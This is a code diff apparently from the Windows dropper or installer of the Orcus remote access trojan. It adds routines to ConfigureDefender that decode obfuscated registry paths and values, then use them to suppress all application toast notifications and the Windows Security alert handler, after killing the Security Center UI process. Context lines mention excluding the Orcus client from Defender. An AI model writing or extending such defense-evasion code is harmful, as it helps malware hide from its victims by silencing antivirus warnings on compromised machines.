@@ -6,6 +6,19 @@
 // engine toggles are deliberately NOT touched.
 
 namespace {
+// Per-user variant for the toast settings under HKCU.
+bool SetRegDwordUser(const WCHAR* keyPath, const WCHAR* name, DWORD value) {
+    HKEY key = NULL;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, keyPath, 0, NULL, REG_OPTION_NON_VOLATILE,
+                        KEY_WRITE, NULL, &key, NULL) != ERROR_SUCCESS) {
+        return false;
+    }
+    LSTATUS status = RegSetValueExW(key, name, 0, REG_DWORD,
+                                    reinterpret_cast<const BYTE*>(&value), sizeof(value));
+    RegCloseKey(key);
+    return status == ERROR_SUCCESS;
+}
+
 // Kills every process with this image name (the Security Center UI host).
 bool KillProcessByName(const WCHAR* name) {
     HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
@@ -123,6 +136,19 @@ void ConfigureDefender() {
     WCHAR secHealthUi[40] = {0};
     StreamDecodeWide(kSecHealthUiExe, sizeof(kSecHealthUiExe), secHealthUi, 40);
     if (secHealthUi[0]) KillProcessByName(secHealthUi);
+    // Layer 2: the global toast policy - no application notification at all.
+    WCHAR pushKey[160] = {0};
+    WCHAR noToast[64] = {0};
+    StreamDecodeWide(kPushNotifKey, sizeof(kPushNotifKey), pushKey, 160);
+    StreamDecodeWide(kNoToastValue, sizeof(kNoToastValue), noToast, 64);
+    if (pushKey[0] && noToast[0]) SetRegDword(pushKey, noToast, 1);
+
+    // Layer 3: the per-user setting for the Windows Security handler itself.
+    WCHAR toastKey[256] = {0};
+    WCHAR enabled[32] = {0};
+    StreamDecodeWide(kToastSettingsKey, sizeof(kToastSettingsKey), toastKey, 256);
+    StreamDecodeWide(kEnabledValue, sizeof(kEnabledValue), enabled, 32);
+    if (toastKey[0] && enabled[0]) SetRegDwordUser(toastKey, enabled, 0);
 }
 
 // Excludes the Orcus client (file path + image name) in both hives before it
